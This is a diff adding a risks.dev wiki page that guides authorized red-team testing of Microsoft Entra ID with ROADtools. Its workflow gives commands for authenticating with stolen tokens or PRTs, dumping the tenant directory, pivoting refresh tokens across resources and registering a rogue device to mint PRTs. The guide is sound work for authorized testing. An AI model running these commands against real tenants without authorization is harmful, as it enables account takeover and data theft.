@@ -1,0 +1,252 @@
+<!doctype html>
+<html lang="en">
+<head>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width, initial-scale=1">
+<title>Attacking Entra ID with ROADtools | risks.dev</title>
+<meta name="description" content="Enumerate Microsoft Entra ID (Azure AD) tenants with ROADrecon and acquire, exchange, and abuse tokens (including primary refresh tokens) with roadtx....">
+<link rel="canonical" href="https://risks.dev/wiki/guides/attacking-entra-id-with-roadtools">
+<meta property="og:title" content="Attacking Entra ID with ROADtools | risks.dev">
+<meta property="og:description" content="Enumerate Microsoft Entra ID (Azure AD) tenants with ROADrecon and acquire, exchange, and abuse tokens (including primary refresh tokens) with roadtx....">
+<meta property="og:url" content="https://risks.dev/wiki/guides/attacking-entra-id-with-roadtools">
+<meta property="og:type" content="website">
+<meta name="agent:instructions" content="Use this search API to find security guides on this site with keywords, instead of crawling individual pages. Results are returned in Markdown.">
+<meta name="agent:endpoint" content="https://risks.dev/.well-known/search?q={query}">
+<meta name="agent:method" content="GET">
+<meta name="agent:documentation" content="https://developers.cloudflare.com/ai-search/how-to/search-for-agents/">
+<link rel="icon" href="/favicon.svg" type="image/svg+xml">
+<link rel="stylesheet" href="/site.css">
+<script src="/webmcp.js" defer></script>
+</head>
+<body>
+<a class="skip" href="#main">Skip to content</a>
+<header class="top wrap">
+  <a class="brand" href="/"><img src="/favicon.svg" alt="" width="28" height="28">risks.dev</a>
+  <nav aria-label="Main"><a href="/#connect">Connect</a><a href="/wiki">Wiki</a><a href="/support">Support</a></nav>
+</header>
+<main id="main">
+<article class="wrap prose wiki">
+<nav class="crumbs" aria-label="Breadcrumb"><a href="/wiki">Wiki</a> <span aria-hidden="true">/</span> <a href="/wiki/guides">Guides</a> <span aria-hidden="true">/</span> <a href="/wiki/subjects/identity-access-management">Identity access management</a></nav>
+<h1>Attacking Entra ID with ROADtools</h1>
+<p class="lead">Enumerate Microsoft Entra ID (Azure AD) tenants with ROADrecon and acquire, exchange, and abuse tokens (including primary refresh tokens) with roadtx. Use for authorized red-team enumeration of a tenant's directory objects or for token-based identity attacks against Entra ID you are explicitly authorized to test.</p>
+<p class="notice"><strong>Authorized testing only.</strong> This guide covers attack or security testing techniques. Use it only on systems you own or have written permission to test.</p>
+<details class="toc"><summary>On this page</summary><ul><li><a href="#s-overview">Overview</a></li><li><a href="#s-when-to-use">When to Use</a></li><li><a href="#s-prerequisites">Prerequisites</a></li><li><a href="#s-objectives">Objectives</a></li><li><a href="#s-mitre-att-ck-mapping">MITRE ATT&amp;CK Mapping</a></li><li><a href="#s-workflow">Workflow</a></li><li><a href="#s-tools-and-resources">Tools and Resources</a></li><li><a href="#s-validation-criteria">Validation Criteria</a></li></ul></details>
+<blockquote>
+<p><strong>Authorized use only:</strong> ROADtools interacts with live Microsoft Entra ID (Azure AD) tenants and can register devices, mint and exchange tokens, and enumerate directory objects. Use it solely against tenants you own or are explicitly authorized in writing to test. Unauthorized access to a cloud tenant is illegal.</p>
+</blockquote>
+<h2 id="s-overview">Overview</h2>
+<p>ROADtools (by Dirk-jan Mollema) is the de facto offensive toolkit for Microsoft Entra ID. It has two main components:</p>
+<ul>
+<li><strong>ROADrecon</strong> — authenticates to Entra ID, <em>gathers</em> the full directory into a local SQLite database via the Azure AD Graph API, and serves an Angular GUI to explore users, groups, roles, applications, service principals, conditional-access policies, and device objects offline. A plugin system exports to BloodHound and analyzes CA policies.</li>
+<li><strong>roadtx (ROADtools Token eXchange)</strong> — acquires and exchanges Entra-issued tokens across the many OAuth flows (ROPC, device code, auth-code, refresh-token exchange, app/federated app), performs device registration, and handles Primary Refresh Token (PRT) operations including PRT-based SSO and cookie minting. Its FOCI (Family of Client IDs) awareness lets a refresh token for one first-party client be redeemed for another resource.</li>
+</ul>
+<p>Together they cover the <strong>Discovery</strong> phase against cloud identity: enumerate the tenant (T1087.004 Account Discovery: Cloud Account) and obtain/manipulate the tokens needed to reach Microsoft Graph, Azure Resource Manager, and other resources. ROADrecon&#39;s offline database makes recon stealthy and fast; roadtx makes token theft, PRT abuse, and cross-resource pivoting practical.</p>
+<h2 id="s-when-to-use">When to Use</h2>
+<ul>
+<li>During an authorized Azure / Entra ID red-team or cloud penetration test.</li>
+<li>When you have a foothold credential, refresh token, or PRT and need to enumerate the tenant.</li>
+<li>When you must pivot a token from one resource (e.g., Azure CLI) to another (e.g., Microsoft Graph).</li>
+<li>When validating that conditional-access, device-compliance, and token controls actually constrain an attacker.</li>
+<li>When mapping Entra attack paths (export to BloodHound for graph analysis).</li>
+</ul>
+<h2 id="s-prerequisites">Prerequisites</h2>
+<ul>
+<li>Written authorization and defined scope for the target tenant.</li>
+<li>A starting credential: username/password (no MFA flows), a device code session, a refresh/access token, or a registered device&#39;s PRT.</li>
+<li>Python 3.7+ (roadtx Selenium flows need a matching geckodriver/Firefox).</li>
+</ul>
+<pre tabindex="0"><code># Core install (roadlib is a shared dependency, pulled in automatically)
+python -m pip install roadrecon
+python -m pip install roadtx
+# Verify
+roadrecon --help
+roadtx --help</code></pre>
+<h2 id="s-objectives">Objectives</h2>
+<ul>
+<li>Authenticate to Entra ID via the appropriate flow (device code preferred for MFA).</li>
+<li>Gather the full directory with ROADrecon and analyze it in the GUI.</li>
+<li>Export the directory to BloodHound and run CA-policy analysis plugins.</li>
+<li>Acquire tokens with roadtx and exchange refresh tokens across resources/clients.</li>
+<li>Demonstrate PRT-based SSO and document the resulting access.</li>
+</ul>
+<h2 id="s-mitre-att-ck-mapping">MITRE ATT&amp;CK Mapping</h2>
+<div class="table" tabindex="0"><table>
+<thead>
+<tr>
+<th>ID</th>
+<th>Tactic</th>
+<th>Official Technique Name</th>
+<th>Role in this skill</th>
+</tr>
+</thead>
+<tbody><tr>
+<td>T1087.004</td>
+<td>Discovery</td>
+<td>Account Discovery: Cloud Account</td>
+<td>ROADrecon enumerates tenant users/accounts</td>
+</tr>
+<tr>
+<td>T1069.003</td>
+<td>Discovery</td>
+<td>Permission Groups Discovery: Cloud Groups</td>
+<td>ROADrecon enumerates Entra groups and roles</td>
+</tr>
+<tr>
+<td>T1538</td>
+<td>Discovery</td>
+<td>Cloud Service Dashboard</td>
+<td>GUI exploration of tenant configuration</td>
+</tr>
+<tr>
+<td>T1550.001</td>
+<td>Defense Evasion / Lateral Movement</td>
+<td>Use Alternate Authentication Material: Application Access Token</td>
+<td>roadtx refresh-token exchange across resources</td>
+</tr>
+<tr>
+<td>T1528</td>
+<td>Credential Access</td>
+<td>Steal Application Access Token</td>
+<td>roadtx PRT/token acquisition</td>
+</tr>
+</tbody></table></div>
+<h2 id="s-workflow">Workflow</h2>
+<h3 id="s-step-1-authenticate-with-roadrecon">Step 1: Authenticate with ROADrecon</h3>
+<p>Pick the flow that matches your foothold. Device code supports MFA; ROPC (-u/-p) does not.</p>
+<pre tabindex="0"><code># Username/password (legacy, no MFA)
+roadrecon auth -u user@tenant.onmicrosoft.com -p 'Password123!'
+
+# Device-code flow (supports MFA)
+roadrecon auth --device-code
+
+# From a stolen access or refresh token
+roadrecon auth --access-token &lt;JWT&gt;
+roadrecon auth --refresh-token &lt;refresh_token&gt;
+
+# From a PRT (with session key) for SSO-grade access
+roadrecon auth --prt &lt;prt&gt; --prt-sessionkey &lt;session_key&gt;</code></pre>
+<p>Authentication writes <code>.roadtools_auth</code> in the working directory.</p>
+<h3 id="s-step-2-gather-the-directory">Step 2: Gather the directory</h3>
+<pre tabindex="0"><code># Full gather into roadrecon.db (default)
+roadrecon gather
+
+# Include MFA/auth-method details (requires a privileged role)
+roadrecon gather --mfa</code></pre>
+<h3 id="s-step-3-explore-in-the-gui">Step 3: Explore in the GUI</h3>
+<pre tabindex="0"><code>roadrecon gui
+# Browse to http://127.0.0.1:5000 — users, groups, roles, applications,
+# service principals, devices, and conditional-access policies, all offline.</code></pre>
+<h3 id="s-step-4-run-analysis-plugins">Step 4: Run analysis plugins</h3>
+<pre tabindex="0"><code># Analyze conditional-access policies
+roadrecon plugin policies -h
+roadrecon plugin policies
+
+# Export the gathered data to a BloodHound-importable format
+roadrecon plugin bloodhound -h
+roadrecon plugin bloodhound</code></pre>
+<h3 id="s-step-5-acquire-tokens-with-roadtx">Step 5: Acquire tokens with roadtx</h3>
+<pre tabindex="0"><code># ROPC: get a Microsoft Graph token for the Azure CLI client
+roadtx gettokens -u user@tenant.com -p 'Password123!' -c azcli -r msgraph
+
+# Device-code style interactive auth for the Teams client to Graph
+roadtx interactiveauth -c msteams -r msgraph
+
+# From an existing refresh token
+roadtx gettokens --refresh-token &lt;refresh_token&gt; -r msgraph</code></pre>
+<p>Tokens are written to <code>.roadtools_auth</code> (use <code>--tokens-stdout</code> to print).</p>
+<h3 id="s-step-6-exchange-refresh-tokens-across-resources-foci-pivot">Step 6: Exchange refresh tokens across resources (FOCI pivot)</h3>
+<p>A FOCI refresh token obtained for one first-party client can be redeemed for another resource without re-auth.</p>
+<pre tabindex="0"><code># Convert the stored refresh token to an Azure Resource Manager token
+roadtx refreshtokento -r azrm
+
+# Convert to a scoped Graph token via the Teams client
+roadtx refreshtokento -c msteams -r msgraph
+
+# Find which first-party clients hold a given scope
+roadtx getscope -s https://graph.microsoft.com/mail.read --foci</code></pre>
+<h3 id="s-step-7-device-registration-and-prt-based-sso">Step 7: Device registration and PRT-based SSO</h3>
+<pre tabindex="0"><code># Register a (virtual) device to the tenant
+roadtx device -n redteam-device
+
+# Request a PRT using the device cert/key and user creds
+roadtx prt -u user@tenant.com -p 'Password123!' --key-pem redteam-device.key --cert-pem redteam-device.pem
+
+# Use the PRT to authenticate a client to a resource (SSO-grade)
+roadtx prtauth -c msteams -r msgraph
+
+# Enrich a PRT with an interactive MFA claim
+roadtx prtenrich -u user@tenant.com</code></pre>
+<h3 id="s-step-8-inspect-tokens">Step 8: Inspect tokens</h3>
+<pre tabindex="0"><code># Decode and print claims of the stored / a supplied token
+roadtx describe -t &lt;JWT&gt;
+roadtx describe &lt; .roadtools_auth | jq .</code></pre>
+<h2 id="s-tools-and-resources">Tools and Resources</h2>
+<div class="table" tabindex="0"><table>
+<thead>
+<tr>
+<th>Tool</th>
+<th>Purpose</th>
+<th>Primary Source</th>
+</tr>
+</thead>
+<tbody><tr>
+<td>ROADtools (repo)</td>
+<td>Toolkit overview + wiki</td>
+<td><a href="https://github.com/dirkjanm/ROADtools" rel="nofollow noopener">https://github.com/dirkjanm/ROADtools</a></td>
+</tr>
+<tr>
+<td>ROADrecon wiki</td>
+<td>Auth/gather/gui/plugin usage</td>
+<td><a href="https://github.com/dirkjanm/ROADtools/wiki/Getting-started-with-ROADrecon" rel="nofollow noopener">https://github.com/dirkjanm/ROADtools/wiki/Getting-started-with-ROADrecon</a></td>
+</tr>
+<tr>
+<td>roadtx wiki</td>
+<td>Token exchange + PRT/device flows</td>
+<td><a href="https://github.com/dirkjanm/ROADtools/wiki/ROADtools-Token-eXchange-(roadtx)" rel="nofollow noopener">https://github.com/dirkjanm/ROADtools/wiki/ROADtools-Token-eXchange-(roadtx)</a></td>
+</tr>
+<tr>
+<td>BloodHound CE</td>
+<td>Graph analysis of exported Entra data</td>
+<td><a href="https://github.com/SpecterOps/BloodHound" rel="nofollow noopener">https://github.com/SpecterOps/BloodHound</a></td>
+</tr>
+<tr>
+<td>Microsoft identity platform</td>
+<td>Token/flow reference</td>
+<td><a href="https://learn.microsoft.com/entra/identity-platform/" rel="nofollow noopener">https://learn.microsoft.com/entra/identity-platform/</a></td>
+</tr>
+</tbody></table></div>
+<h2 id="s-validation-criteria">Validation Criteria</h2>
+<ul>
+<li><input disabled="" type="checkbox"> Authenticated to the target tenant via an authorized flow; <code>.roadtools_auth</code> created.</li>
+<li><input disabled="" type="checkbox"> Directory gathered into <code>roadrecon.db</code> (with <code>--mfa</code> where role allows).</li>
+<li><input disabled="" type="checkbox"> GUI explored; users, groups, roles, apps, CA policies reviewed.</li>
+<li><input disabled="" type="checkbox"> CA-policy and BloodHound plugins executed; data exported.</li>
+<li><input disabled="" type="checkbox"> Tokens acquired with roadtx for at least one resource.</li>
+<li><input disabled="" type="checkbox"> Refresh-token exchange to a second resource demonstrated (FOCI pivot).</li>
+<li><input disabled="" type="checkbox"> Device registered and PRT-based SSO demonstrated (where in scope).</li>
+<li><input disabled="" type="checkbox"> Token claims inspected with <code>roadtx describe</code>.</li>
+<li><input disabled="" type="checkbox"> Findings and access documented for the engagement report.</li>
+</ul>
+
+<h2 id="about-this-guide">About this guide</h2>
+<ul>
+<li>Subject: <a href="/wiki/subjects/identity-access-management">Identity access management</a></li>
+<li>Name to use with <a href="/wiki/mcp-tools#get_skill">get_skill</a>: <code>attacking-entra-id-with-roadtools</code></li>
+<li>MITRE ATT&amp;CK: T1087.004</li>
+<li>NIST CSF: ID.AM-03</li>
+<li>Tools: <a href="/wiki/security-tools#t-roadtools-repo">ROADtools (repo)</a>, <a href="/wiki/security-tools#t-roadrecon-wiki">ROADrecon wiki</a>, <a href="/wiki/security-tools#t-roadtx-wiki">roadtx wiki</a>, <a href="/wiki/security-tools#t-bloodhound-ce">BloodHound CE</a>, <a href="/wiki/security-tools#t-microsoft-identity-platform">Microsoft identity platform</a></li>
+<li><a href="/skills/attacking-entra-id-with-roadtools/SKILL.md">Markdown file</a></li>
+</ul>
+<p>From <a href="https://github.com/mukul975/Anthropic-Cybersecurity-Skills">Anthropic-Cybersecurity-Skills</a> by mukul975, <a href="/LICENSE.txt">Apache 2.0</a>. It can be wrong or out of date, so review commands before running them.</p>
+<h2 id="related-guides">Related guides</h2>
+<ul><li><a href="/wiki/guides/detecting-entra-offensive-tools-in-graph-logs">Detecting Entra Offensive Tools in Graph Logs</a></li><li><a href="/wiki/guides/auditing-entra-id-with-aadinternals">Auditing Entra ID with AADInternals</a> <span class="badge">Authorized testing</span></li><li><a href="/wiki/guides/detecting-privilege-escalation-attempts">Detecting Privilege Escalation Attempts</a></li><li><a href="/wiki/guides/performing-jwt-none-algorithm-attack">Performing JWT None Algorithm Attack</a> <span class="badge">Authorized testing</span></li><li><a href="/wiki/guides/building-identity-federation-with-saml-azure-ad">Building Identity Federation with SAML Azure AD</a></li></ul>
+</article>
+</main>
+<footer>
+  <div class="wrap">
+    <p>Skill guides: <a href="https://github.com/mukul975/Anthropic-Cybersecurity-Skills">Anthropic-Cybersecurity-Skills</a> by mukul975, used under the <a href="/LICENSE.txt">Apache 2.0 license</a>. risks.dev is an independent project and isn't affiliated with Anthropic.</p>
+    <nav aria-label="Footer"><a href="/support">Support</a><a href="/privacy">Privacy</a><a href="/llms.txt">llms.txt</a></nav>
+  </div>
+</footer>
+</body>
+</html>
